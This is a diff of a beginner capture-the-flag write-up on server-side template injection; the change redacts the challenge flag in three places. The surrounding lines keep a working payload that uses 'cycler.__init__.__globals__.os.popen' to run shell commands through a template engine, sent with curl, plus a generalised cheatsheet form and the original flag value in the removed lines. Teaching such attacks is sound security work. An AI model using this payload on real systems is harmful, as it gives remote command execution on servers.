@@ -137,7 +137,7 @@ curl -s --data-urlencode 'message={{cycler.__init__.__globals__.os.popen("cat /f
 Expected output:
 
 ```html
-<h2>Hello, safctf{ac4c0d4a503d4ef281530c5ca9dc8fa4}</h2>
+<h2>Hello, safctf{REDACTED}</h2>
 ```
 
 **What to look for:** the `safctf{...}` value in the `<h2>` — that is the flag.
@@ -157,7 +157,7 @@ Expected output:
 The flag is printed by `cat /flag` and echoed inside the greeting:
 
 ```
-safctf{ac4c0d4a503d4ef281530c5ca9dc8fa4}
+safctf{REDACTED}
 ```
 
 ## 7. Why This Works (Beginner Explanation)
@@ -206,7 +206,7 @@ string as a template" for convenience — a shortcut that should never ship.
   `{{cycler.__init__.__globals__.os.popen("<cmd>").read()}}`.
 - Cheatsheet:
   `curl -s --data-urlencode 'message={{cycler.__init__.__globals__.os.popen("cat /flag").read()}}' http://TARGET/`
-- **Flag:** `safctf{ac4c0d4a503d4ef281530c5ca9dc8fa4}`
+- **Flag:** `safctf{REDACTED}`
 
 You just turned "hello world" into "hello root" — SSTI is one of the highest-impact
 web bugs you can learn, and you have the pattern now.
